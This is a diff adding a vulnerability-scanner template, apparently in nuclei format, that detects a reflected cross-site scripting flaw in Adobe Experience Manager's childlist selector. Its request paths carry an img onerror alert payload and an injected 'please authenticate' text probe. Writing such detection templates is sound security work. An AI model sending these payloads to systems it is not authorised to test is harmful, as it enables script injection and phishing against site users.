@@ -1,0 +1,39 @@
+id: aem-xss-childlist
+name: Adobe Experience Manager Childlist Selector - Cross-Site Scripting
+author: theabhinavgaur
+severity: medium
+description: Adobe Experience Manager contains a cross-site scripting vulnerability via requests using the childlist selector when a dispatcher does not respect the content type responded by AEM and flips from application/json to text/html. As a consequence, the reflected suffix is executed and interpreted in the browser.
+tags:
+- xss
+- aem
+- adobe
+- misconfig
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-80
+  cvss-score: 5.4
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /2QQg<img src=x data'a'onerror=alert(domain)>.childrenlist.html
+  - /ewT5<br><br>please%20authenticate<br><br>.childrenlist.html
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <img src="x" data onerror="alert(domain)"/>
+    - <br /><br />please authenticate<br /><br />
+  - type: word
+    words:
+    - data-coral-columnview-id
+  - type: dsl
+    dsl:
+    - contains(content_type, "text/html")
+  - type: status
+    status:
+    - 200
